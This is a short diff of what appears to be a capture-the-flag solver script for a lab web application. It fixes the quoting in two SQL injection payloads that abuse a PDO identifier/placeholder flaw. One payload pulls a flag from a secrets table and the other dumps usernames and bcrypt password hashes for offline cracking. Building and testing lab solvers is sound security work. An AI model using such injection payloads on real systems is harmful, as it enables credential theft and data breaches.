@@ -74,7 +74,7 @@ request("/register.php", {"username":"student", "password":"student-pass-2026"})
 login("student", "student-pass-2026")
 
 # Flag 01: extract the private challenge row using the original PDO identifier/placeholder flaw.
-page = sqli("SELECT flag AS `'x FROM challenge_secrets WHERE name=0x696e76656e746f72795f6175646974")
+page = sqli("SELECT flag AS `'x` FROM challenge_secrets WHERE name=0x696e76656e746f72795f6175646974")
 values = table_values(page)
 flag01 = next((v for v in values if v.startswith("TTP{")), None)
 if flag01 != EXPECTED["flag01"]:
@@ -82,7 +82,7 @@ if flag01 != EXPECTED["flag01"]:
 
 # Use the same injection to retrieve the auctioneer bcrypt hash, then crack the small
 # known lab dictionary with the system crypt implementation.
-page = sqli("SELECT concat(username,0x3a,password) AS `'x FROM users")
+page = sqli("SELECT concat(username,0x3a,password) AS `'x` FROM users")
 values = table_values(page)
 row = next((v for v in values if v.startswith("auctioneer:")), None)
 if not row:
